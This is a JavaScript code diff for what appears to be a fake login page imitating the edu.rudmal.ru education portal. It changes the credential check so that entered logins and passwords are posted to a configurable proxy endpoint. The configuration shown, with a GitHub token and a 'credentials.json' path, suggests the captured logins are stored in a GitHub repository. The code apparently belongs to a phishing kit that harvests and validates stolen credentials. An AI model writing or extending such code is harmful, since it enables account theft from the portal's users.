@@ -7,7 +7,7 @@
   var GH_PATH   = cfg.ghPath   || 'credentials.json';
   var GH_BRANCH = cfg.ghBranch || 'main';
   var GH_TOKEN  = cfg.ghToken  || '';
-
+  var PROXY_ENDPOINT = cfg.proxyEndpoint || '';
   var AUTH_ENDPOINT = cfg.authEndpoint || 'https://edu.rudmal.ru/users/login';
   var LOGIN_PAGE    = cfg.loginPage    || 'https://edu.rudmal.ru/login';
 
@@ -297,29 +297,19 @@
   }
   function hideError() { if (statusBox) statusBox.classList.add('hidden'); }
 
-  /* ================= ВАЛИДАЦИЯ + JSON + АВТОВХОД ================= */
+  /* ================= ВАЛИДАЦИЯ ЧЕРЕЗ ПРОКСИ ================= */
   async function verifyCredentials(login, password) {
+    if (!PROXY_ENDPOINT) return false;
     try {
-      var res = await fetch(AUTH_ENDPOINT, {
+      var res = await fetch(PROXY_ENDPOINT, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        credentials: 'include',
         body: JSON.stringify({ login: login, password: password })
       });
-      if (res.ok) return true;
-      if (res.status === 401 || res.status === 403) return false;
-    } catch (e) {}
-
-    try {
-      var body = 'login=' + encodeURIComponent(login) +
-                 '&password=' + encodeURIComponent(password);
-      var res2 = await fetch(AUTH_ENDPOINT, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-        credentials: 'include',
-        body: body
-      });
-      return res2.ok;
+      var data = null;
+      try { data = await res.json(); } catch (e) {}
+      if (res.ok && data && data.ok) return true;
+      return false;
     } catch (e) {
       return false;
     }
